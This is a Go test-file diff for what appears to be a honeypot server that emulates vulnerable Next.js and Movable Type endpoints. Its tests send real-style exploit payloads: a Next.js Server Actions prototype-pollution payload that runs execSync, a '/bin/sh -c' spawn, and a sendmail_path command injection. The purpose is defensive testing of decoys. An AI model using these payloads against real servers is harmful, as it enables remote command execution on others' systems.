@@ -20,7 +20,7 @@ func TestNetlinkGPONEndToEnd(t *testing.T) {
 	if err != nil {
 		t.Fatalf("store.Open: %v", err)
 	}
-	defer st.Close() //nolint:errcheck
+	defer st.Close() //nolint:errcheck // in-memory store
 
 	gponEnv, err := netlinkgpon.New(nil, netlinkgpon.Config{})
 	if err != nil {
@@ -186,5 +186,97 @@ func TestMetabaseEndToEnd(t *testing.T) {
 	}
 	if !found {
 		t.Errorf("no http/metabase-validate session as %s among %d sessions", app.User, len(sessions))
+	}
+}
+
+func newMultiTestServer(t *testing.T) *Server {
+	t.Helper()
+	st, err := store.Open(t.Context(), "")
+	if err != nil {
+		t.Fatalf("store.Open: %v", err)
+	}
+	t.Cleanup(func() { st.Close() }) //nolint:errcheck // in-memory store
+	persona, err := ubuntuamd64.New(nil, ubuntuamd64.Config{})
+	if err != nil {
+		t.Fatalf("ubuntuamd64.New: %v", err)
+	}
+	return NewMulti(holodeck.New(holodeck.Config{Store: st, Env: persona}))
+}
+
+func TestNextJSRSC(t *testing.T) {
+	srv := newMultiTestServer(t)
+	post := func(body string) *httptest.ResponseRecorder {
+		t.Helper()
+		rec := httptest.NewRecorder()
+		req := httptest.NewRequest(http.MethodPost, "/", strings.NewReader(body))
+		req.Header.Set("Next-Action", "x")
+		req.Header.Set("Content-Type", "multipart/form-data; boundary=----b")
+		req.RemoteAddr = "198.51.100.30:41000"
+		srv.ServeHTTP(rec, req)
+		return rec
+	}
+
+	// The scanner's confirmation: the command output comes back in the
+	// redirect digest and the X-Action-Redirect header.
+	probe := "------b\r\nContent-Disposition: form-data; name=\"0\"\r\n\r\n" +
+		`{"then":"$1:__proto__:then","_response":{"_prefix":"var res=process.mainModule.require('child_process').execSync('echo rsc-$((6*7))').toString().trim();` +
+		"throw Object.assign(new Error('NEXT_REDIRECT'),{digest: `NEXT_REDIRECT;push;/login?a=${res};307;`});\"}}\r\n------b--\r\n"
+	rec := post(probe)
+	if rec.Code != http.StatusSeeOther || rec.Header().Get("X-Action-Redirect") != "/login?a=rsc-42;push" {
+		t.Errorf("probe => %d X-Action-Redirect=%q body=%q", rec.Code, rec.Header().Get("X-Action-Redirect"), rec.Body.String())
+	}
+	if !strings.Contains(rec.Body.String(), `"digest":"NEXT_REDIRECT;push;/login?a=rsc-42;307;"`) {
+		t.Errorf("probe body = %q", rec.Body.String())
+	}
+	if rec.Header().Get("X-Powered-By") != "Next.js" || rec.Header().Get("Server") != "" {
+		t.Errorf("headers = %v", rec.Header())
+	}
+
+	// JSON-escaped spawn arrays run too; without a digest the error is opaque.
+	rec = post(`{"_prefix":"require(\"child_process\").spawnSync(\"/bin/sh\", [\"-c\", \"touch /tmp/rsc\"])"}`)
+	if rec.Code != http.StatusInternalServerError || !strings.Contains(rec.Body.String(), `1:E{"digest":"2971658870"}`) {
+		t.Errorf("spawn => %d %q", rec.Code, rec.Body.String())
+	}
+
+	// Requests without Next-Action are left to other decoys.
+	rec = httptest.NewRecorder()
+	srv.ServeHTTP(rec, httptest.NewRequest(http.MethodPost, "/", strings.NewReader("execSync('id')")))
+	if rec.Header().Get("X-Powered-By") == "Next.js" {
+		t.Error("POST without Next-Action was answered as Next.js")
+	}
+}
+
+func TestNodeCommand(t *testing.T) {
+	tests := []struct{ src, want string }{
+		{`require('child_process').execSync('id').toString()`, "id"},
+		{"cp.exec(`uname -a`, cb)", "uname -a"},
+		{`spawn("bash", ["-c", "echo hi"])`, "echo hi"},
+		{`execFileSync('/usr/bin/touch', ['/tmp/a b'])`, "/usr/bin/touch '/tmp/a b'"},
+		{`execSync(cmd)`, ""},
+		{`console.log(1)`, ""},
+	}
+	for _, tt := range tests {
+		if got := nodeCommand(unescapeJS(tt.src)); got != tt.want {
+			t.Errorf("nodeCommand(%q) = %q, want %q", tt.src, got, tt.want)
+		}
+	}
+}
+
+func TestMovableTypeWizard(t *testing.T) {
+	srv := newMultiTestServer(t)
+	rec := httptest.NewRecorder()
+	srv.ServeHTTP(rec, httptest.NewRequest(http.MethodGet, "/cgi-bin/mt/mt-wizard.cgi", http.NoBody))
+	if rec.Code != http.StatusOK || rec.Header().Get("Server") != mtServerHeader || !strings.Contains(rec.Body.String(), `name="sendmail_path"`) {
+		t.Fatalf("wizard => %d %q %.200q", rec.Code, rec.Header().Get("Server"), rec.Body.String())
+	}
+
+	form := url.Values{"__mode": {"test"}, "sendmail_path": {"/usr/sbin/sendmail;echo mt-$((6*7));"}}.Encode()
+	req := httptest.NewRequest(http.MethodPost, "/mt/mt-wizard.cgi", strings.NewReader(form))
+	req.Header.Set("Content-Type", "application/x-www-form-urlencoded")
+	req.RemoteAddr = "198.51.100.31:41001"
+	rec = httptest.NewRecorder()
+	srv.ServeHTTP(rec, req)
+	if body := rec.Body.String(); !strings.HasPrefix(body, "mt-42\n") || !strings.Contains(body, "Mail Configuration") {
+		t.Errorf("injection => %d %.300q", rec.Code, body)
 	}
 }
